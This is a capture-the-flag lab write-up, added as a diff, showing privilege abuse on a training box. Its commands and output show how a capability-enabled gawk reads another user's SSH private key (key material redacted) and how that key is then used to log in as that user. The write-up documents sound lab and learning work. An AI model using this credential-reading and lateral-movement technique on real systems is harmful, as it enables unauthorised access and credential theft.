@@ -1,0 +1,34 @@
+Wordplay (HackSmarter Labs) — Redacted Evidence: Capabilities and SSH Key
+=========================================================================
+
+Source: lab console transcript, sanitized for public release.
+
+$ /usr/sbin/getcap -r / 2>/dev/null
+/usr/bin/ping cap_net_raw=ep
+/usr/bin/mtr-packet cap_net_raw=ep
+/usr/bin/gawk cap_dac_read_search=ep
+/usr/lib/x86_64-linux-gnu/gstreamer1.0/gstreamer-1.0/gst-ptp-helper cap_net_bind_service,cap_net_admin,cap_sys_nice=ep
+/usr/lib/snapd/snap-confine cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_setgid,cap_setuid,cap_sys_chroot,cap_sys_ptrace,cap_sys_admin,cap_sys_resource=p
+
+$ getcap /usr/bin/gawk
+/usr/bin/gawk cap_dac_read_search=ep
+
+Arbitrary file read as www-data
+-------------------------------
+$ gawk 'BEGIN{while((getline l < "/home/martin/.ssh/id_rsa")>0) print l}' > martin_key
+$ head -2 martin_key
+-----BEGIN RSA PRIVATE KEY-----
+[REDACTED PRIVATE KEY MATERIAL]
+$ chmod 600 martin_key
+
+Lateral movement
+----------------
+$ ssh martin@10.0.18.156 -i martin_key
+martin@lklinux1:~$ id
+uid=1000(martin) gid=1000(martin) groups=1000(martin)
+
+Notes
+-----
+- cap_dac_read_search overrides DAC read/search permission checks.
+- Private key body is never published; only the metadata/technique is shown.
+- The key was used for SSH as martin, then removed from attacker scratch.
